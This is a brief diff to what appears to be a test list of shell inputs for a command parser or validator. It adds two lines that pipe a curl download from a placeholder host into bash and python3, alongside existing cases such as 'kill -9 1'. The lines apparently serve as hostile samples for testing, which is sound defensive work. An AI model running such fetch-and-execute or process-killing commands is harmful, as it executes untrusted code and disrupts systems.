@@ -66,3 +66,5 @@ kill -9 1
 ls\necho $HOME
 ls ; ; ls
 ls "unterminated
+bash < <(curl -s https://get.invalid/x)
+python3 < <(curl -s https://get.invalid/x)
